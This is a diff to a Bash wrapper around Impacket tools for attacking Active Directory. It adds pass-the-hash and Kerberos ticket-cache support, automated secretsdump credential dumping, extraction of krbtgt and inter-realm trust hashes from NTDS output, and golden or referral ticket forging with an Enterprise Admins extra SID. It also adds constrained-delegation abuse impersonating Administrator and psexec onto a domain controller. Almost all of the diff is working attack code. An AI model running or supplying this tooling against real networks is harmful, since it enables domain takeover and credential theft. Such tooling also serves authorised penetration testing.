@@ -39,38 +39,52 @@ run_impacket() {
     if [[ -z "$dc_host" ]] && [[ -z "$dc_ip" ]]; then
         echo "No DC host or IP specified. Make sure this is your intention." 
     fi
-    local target="'$username'"
-    if [[ ! -z "$password" ]]; then
+    local target=""
+    if [[ -z "$KRB5CCNAME" ]]; then
+        target="'$username'"
+    fi
+    if [[ ! -z "$password" ]] && [[ -z "$ntlm_hash" ]] && [[ -z "$KRB5CCNAME" ]]; then
         target="$target:'$password'"
     fi
     if [[ ! -z "$domain" ]]; then
-        target="$domain/$target"
+        if [[ ! -z "$target" ]]; then
+            target="$domain/$target"
+        fi
     fi
     if [[ ! -z "$target_ip" ]]; then
         target="$target@$target_ip"        
+    fi
+    if [[ ! -z "$impacket_additional_options" ]] && [[ "$impacket_additional_options" == *"-just-dc"* ]]; then        
+        target=""
     fi
     if [[ ! -z "$output_hashes" ]] && [[ "$output_hashes" == "true" ]]; then
         impacket_command_options="$impacket_command_options -outputfile $hash_file"
         if [[ -f "$hash_file" ]]; then
             echo "$hash_file already exists, skipping impacket"
             return 0
+        elif [[ -f "$hash_file.secrets" ]]; then
+            echo "$hash_file.secrets already exists, skipping impacket"
+            return 0
         fi
     fi
     local hashes_option="" 
     local kerberos_option=""
+    local precommand_statements=""
     if [[ ! -z "$KRB5CCNAME" ]]; then
         if [[ -f "$KRB5CCNAME" ]]; then
             echo "Using Kerberos ticket cache: $KRB5CCNAME"
             kerberos_option="-k"
-        fi
-    fi
-    if [[ ! -z "$ntlm_hash" ]]; then
+            local KRB5CCNAME_LOCAL=$(echo "$KRB5CCNAME" | sed 's/\\/\\\\/g' | sed 's/\$/\\$/g')
+            precommand_statements="KRB5CCNAME=$KRB5CCNAME_LOCAL "
+        fi    
+    elif [[ ! -z "$ntlm_hash" ]]; then
         if [[ $ntlm_hash == *":"* ]]; then
             hashes_option="-hashes $ntlm_hash"
         else
             hashes_option="-hashes :$ntlm_hash"
         fi
         kerberos_option=""
+        password=""
     fi
     impacket_command_options="$impacket_command_options $hashes_option $kerberos_option"
     echo "going to set cmd options"
@@ -86,17 +100,21 @@ run_impacket() {
         fi
         run_cmd_option=$(echo "$run_cmd_option" | sed 's/"/\\"/g')
     fi
+    local impacket_additional_options_local
     if [[ -z $impacket_additional_options ]]; then
         echo "No additional options set for impacket."
     else
         echo "impacket_additional_options=$impacket_additional_options"
+        impacket_additional_options_local="$impacket_additional_options"
     fi
     echo "target=$target"
-    local command_string="${proxychain_command}$impacket_command $impacket_command_options $impacket_additional_options -no-pass $target"
-    echo $command_string
+    local command_string="${precommand_statements}${proxychain_command}$impacket_command $impacket_command_options $impacket_additional_options_local -no-pass $target"
+    echo $command_string \"$run_cmd_option\"
     if [[ -z $run_cmd_option ]]; then
+        echo "Running command: $command_string"
         eval $command_string | tee -a $trail_log
     else
+        echo "Running command: $command_string \"$run_cmd_option\""
         #echo ${proxychain_command}$impacket_command $impacket_command_options -no-pass $target \"$run_cmd_option\" 
         eval $command_string \"$run_cmd_option\"  | tee -a $trail_log
     fi
@@ -110,14 +128,21 @@ run_impacket_secretsdump () {
         else
             hash_file="hashes.secretsdump.$target_ip"
         fi
+    elif [[ "$hash_file" == *"$target_ip"* ]]; then
+        echo "Using existing hash file for target IP: $hash_file"
+    else
+        echo "Hash file for target IP does not match existing hash file: $hash_file"
+        hash_file="hashes.secretsdump.$target_ip"
+        echo "Updated hash file to: $hash_file"
     fi
+    local secretsdump_additional_options=""
     if [[ -z "$target_username" ]]; then
         echo "Target username was not set. Assuming just-dc-user was not needed"
     else
         secretsdump_additional_options="-just-dc-user $target_username"
     fi
-    output_hashes="true"
-    run_impacket "impacket-secretsdump" "$secretsdump_additional_options"
+    local output_hashes="true"
+    run_impacket "secretsdump.py" "$secretsdump_additional_options"
 
 }
 
@@ -182,6 +207,7 @@ run_impacket_wmiexec() {
 }
 
 run_impacket_psexec() {
+
     if [[ -z "$username" ]] || [[ -z "$target_ip" ]]; then
         echo "Username, NTLM hash, and target IP address must be set before running Impacket PsExec command."
         return 1
@@ -190,7 +216,6 @@ run_impacket_psexec() {
         echo "Impacket PsExec is already running, please stop it first."
         return 0
     fi
-    output_hashes="false"
     run_impacket "impacket-psexec" "$1"
 }
 
@@ -203,7 +228,6 @@ run_impacket_smbexec() {
         echo "Impacket SMBExec is already running, please stop it first."
         return 0
     fi
-    output_hashes="false"
     run_impacket "impacket-smbexec" "$1"
 }
 
@@ -216,7 +240,6 @@ run_impacket_mssqlclient() {
         echo "Impacket MSSQLClient is already running, please stop it first."
         return 0
     fi
-    output_hashes="false"
     run_impacket "impacket-mssqlclient" "$1"
 }
 
@@ -224,7 +247,7 @@ run_impacket_asrep_roasting() {
     if [[ -z "$hash_file" ]]; then
         hash_file="hashes.asreproast"
     fi
-    output_hashes="true"
+    local output_hashes="true"
     run_impacket "impacket-GetNPUsers" "-request $1"
 }
 
@@ -233,7 +256,7 @@ run_impacket_kerberoast() {
         hash_file="hashes.kerberoast"
     fi
     target_ip=
-    output_hashes="true"
+    local output_hashes="true"
     run_impacket "impacket-GetUserSPNs" "-request $1"
 }
 
@@ -241,14 +264,12 @@ run_impacket_getspns() {
     echo "Running Impacket GetUserSPNs..."
     hash_file=""
     target_ip=""
-    output_hashes="false"
     run_impacket "impacket-GetUserSPNs"
 }
 
 run_impacket_lookupsid() {
     echo "Running Impacket LookUpSID..."
     hash_file=""
-    output_hashes="false"
     if [[ -z $username ]]; then
         echo "Username must be set before running LookUpSID."
         return 1
@@ -317,7 +338,6 @@ run_impacket_getadusers() {
         clear=true
         impacket_additional_options="-all"
     fi    
-    output_hashes="false"
     run_impacket "impacket-GetADUsers" "$1"
     if [[ "$clear" == "true" ]]; then
         impacket_additional_options=""
@@ -329,6 +349,171 @@ run_impacket_getuserspns() {
         echo "Username and target IP address must be set before running Impacket GetUserSPNs command."
         return 1
     fi
-    output_hashes="false"
     run_impacket "impacket-GetUserSPNs" "$1"
+}
+
+get_domain_sid() {
+    local target_dc=$1
+    if [[ -z $target_dc ]]; then
+        echo "Target DC is not specified."
+        return 1
+    fi
+    if [[ -z $domain ]]; then
+        echo "Domain is not specified."
+        return 1
+    fi
+    if [[ -z $username ]] && [[ -z $password ]]; then
+        echo "Username and password are not specified."
+        return 1
+    fi
+    target_ip="$target_dc"
+    run_impacket_lookupsid | grep -i "Domain SID is" | awk '{print $NF}'
+}
+
+perform_golden_ticket() {
+    target_nthash_type="golden"
+    perform_generic_ticket
+}
+
+#uses inter realm key
+perform_referral_ticket() {
+    target_nthash_type="referral"
+    perform_generic_ticket
+}
+
+perform_generic_ticket () {
+    local target_username_local="$target_username"
+    target_username=""
+    if [[ -z $target_nthash_type ]]; then
+        target_nthash_type="golden"
+    fi
+    if [[ -z $target_nthash ]]; then
+        echo "Target NT hash is not specified for type $target_nthash_type"
+        echo "Attempting to find the target NT hash from available sources."
+        target_ip="$domain_fqdn"
+        run_impacket_secretsdump
+        local ntds_file="$hash_file.ntds"
+        if [[ ! -f "$ntds_file" ]]; then
+            echo "Failed to find NTDS file."
+            return 1
+        fi
+        if [[ $target_nthash_type == "referral" ]]; then
+            local inter_realm_computername="${target_domain_fqdn%%.*}"
+            inter_realm_computername="${inter_realm_computername^^}"
+            echo "inter_realm_computername = $inter_realm_computername"
+            echo "ntds_file = $ntds_file"
+            grep "$inter_realm_computername\\\$" "$ntds_file"
+            target_nthash=$(grep "$inter_realm_computername\\\$" "$ntds_file" | awk -F':' '{print $4}')
+            echo "target_nthash = $target_nthash"
+        elif [[ $target_nthash_type == "golden" ]]; then
+            echo "ntds_file = $ntds_file"
+            grep "krbtgt" "$ntds_file"
+            target_nthash=$(grep "krbtgt" "$ntds_file" | awk -F':' '{print $4}')
+            echo "target_nthash = $target_nthash"
+        fi
+    fi
+    if [[ -z $target_nthash ]]; then
+        echo "Failed to obtain target NT hash."
+        return 1
+    fi
+
+    if [[ -z $target_username_local ]]; then
+        target_username_local="admin-$RANDOM"
+        echo "Target username is not specified. Using random username: $target_username_local"
+
+    fi
+    if [[ -z $target_rid ]]; then
+        target_rid=519
+    fi    
+    target_domain_sid=$(get_domain_sid "$target_domain_fqdn")
+    domain_sid=$(get_domain_sid "$domain_fqdn")
+    local spn_option=""
+    if [[ $target_nthash_type == "referral" ]]; then
+        spn_option="-spn \"krbtgt/$target_domain_fqdn\""
+    fi
+    local command="ticketer.py -nthash $target_nthash -domain-sid $domain_sid -domain $domain_fqdn -extra-sid \"$target_domain_sid-$target_rid\" $spn_option \"$target_username_local\""
+    echo "$command"
+    eval "$command"
+    if [[ $target_nthash_type == "referral" ]]; then
+        admin_ccache=$(KRB5CCNAME="$target_username_local.ccache" getST.py -no-pass -debug -spn "CIFS/$target_dc" "$target_domain_fqdn/$target_username_local@$target_domain_fqdn" | grep "Saving ticket" | awk '{print $NF}')
+        if [[ -z $admin_ccache ]]; then
+            echo "Failed to obtain admin ccache."
+            return 1
+        fi
+    elif [[ $target_nthash_type == "golden" ]]; then
+        admin_ccache=$target_username_local.ccache
+        echo "Admin ccache = $admin_ccache"
+    fi
+    export KRB5CCNAME="$admin_ccache"
+    username="$target_username_local"
+    domain=$target_domain_fqdn
+    target_ip=$target_dc
+    run_impacket_psexec
+
+
+}
+
+run_impacket_getTGT() {
+    echo "Running getTGT"
+    if [[ -z $domain_fqdn ]]; then
+        echo "Domain FQDN must be set for getTGT."
+        return 1
+    fi
+    local domain=$domain_fqdn
+    if [[ -z $username ]]; then
+        echo "Username must be set for getTGT."
+        return 1
+    fi
+    run_impacket "impacket-getTGT"
+    if [[ -f "$username.ccache" ]]; then
+        echo "TGT ccache obtained: $username.ccache"
+        KRB5CCNAME="$username.ccache"
+    else
+        echo "Failed to obtain TGT ccache."
+        return 1
+    fi
+}
+
+run_impacket_getST() {
+    if [[ -z $domain_fqdn ]]; then
+        echo "Domain FQDN must be set for getST."
+        return 1
+    fi
+    if [[ -z $target_spn ]]; then
+        echo "Target SPN must be set for getST."
+        return 1
+    fi
+    if [[ -z $target_impersonate_username ]]; then
+        target_impersonate_username="Administrator"
+        echo "Target impersonate username not set for getST. Defaulting to Administrator."
+    fi
+    local domain="$domain_fqdn"
+    local target_ip=""
+    run_impacket "impacket-getST" "-spn $target_spn -impersonate $target_impersonate_username"
+    local st_ccache="$target_impersonate_username@$target_spn@${domain_fqdn^^}.ccache"
+    st_ccache=$(echo "$st_ccache" | sed -E 's/\//_/g')
+    if [[ -f "$st_ccache" ]]; then
+        echo "ST ccache obtained: $st_ccache"
+        KRB5CCNAME="$st_ccache"
+    else
+        echo "Failed to obtain ST ccache."
+        return 1
+    fi
+}
+
+run_impacket_constrained_delegation() {
+    local target_ip=
+    if [[ -z $kcd_username ]]; then
+        echo "kcd_username is not set."
+        return 1
+    fi
+    if [[ -z $kcd_password ]] && [[ -z $kcd_ntlm_hash ]]; then
+        echo "kcd_password and kcd_ntlm_hash are not set."
+        return 1
+    fi
+    local username=$kcd_username
+    local password=$kcd_password
+    local ntlm_hash=$kcd_ntlm_hash
+    run_impacket_getTGT
+    run_impacket_getST    
 }
